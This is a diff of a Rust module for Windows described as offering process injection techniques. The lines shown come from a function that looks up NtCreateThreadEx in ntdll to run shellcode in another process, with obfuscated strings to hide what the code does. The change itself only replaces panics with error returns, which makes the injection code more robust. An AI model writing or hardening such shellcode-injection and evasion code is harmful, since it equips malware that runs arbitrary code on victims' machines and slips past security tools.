@@ -1,4 +1,4 @@
-﻿#![cfg(target_os = "windows")]
+#![cfg(target_os = "windows")]
 //! Process Injection Module
 //! 
 //! This module provides various process injection techniques for Windows.
@@ -265,14 +265,20 @@ impl ProcessInjector {
     fn inject_nt_create_thread(&self, shellcode: &[u8]) -> InjectionResult {
         unsafe {
             // Get NtCreateThreadEx address
-            let ntdll = CString::new(obfstr::obfstr!("ntdll.dll").to_string()).unwrap();
+            let ntdll = match CString::new(obfstr::obfstr!("ntdll.dll").to_string()) {
+                Ok(s) => s,
+                Err(_) => return InjectionResult::Failed("CString alloc failed".to_string()),
+            };
             let h_ntdll = GetModuleHandleA(ntdll.as_ptr());
             
             if h_ntdll.is_null() {
                 return InjectionResult::Failed("ntdll not found".to_string());
             }
 
-            let func_name = CString::new("NtCreateThreadEx").unwrap();
+            let func_name = match CString::new("NtCreateThreadEx") {
+                Ok(s) => s,
+                Err(_) => return InjectionResult::Failed("CString alloc failed".to_string()),
+            };
             let nt_create_thread_ex = GetProcAddress(h_ntdll, func_name.as_ptr());
             
             if nt_create_thread_ex.is_null() {
